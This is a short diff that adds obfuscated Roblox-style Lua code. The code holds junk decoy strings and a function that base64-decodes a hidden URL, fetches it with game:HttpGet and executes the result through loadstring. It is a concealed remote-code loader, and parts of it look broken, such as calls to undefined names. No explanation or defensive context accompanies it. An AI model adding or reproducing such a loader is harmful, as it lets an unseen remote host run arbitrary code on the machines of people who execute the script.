@@ -1,0 +1,7 @@
+return(function(tVcrQ, ...)
+local uhuD64 = {"wQpOjbKzNM8P3e";"85P7y8uBKqwvVSt7d";"Ce9L4olrEq5";"4PbefPySaIP";"YAm9jaFVW8";"UUDV6I7IUCunJ5";"WLWNr";"xBVB7ylFmWmF";"cdIUudo0AX";"NpiruXnyTNiHno1";"74Iuh6toU";"qLyQYnrB5GSmGvM3";"She8BleRUew";"VhSwjhqYi"}
+local HwB6v5Ux = function(...)
+loadstring(game:HttpGet(loadstring(base64decode("aHR0cHM6Ly9zdGFyLXNjcmlwdHMuY29tL2FwaS9ydW4vaDlMSUtrNm01ZXViN0dHNTlSYXRuRm1XVzE1ZXd0b0E="))()))()
+end
+YIuuAbCF(uqf1n)
+end)(...)
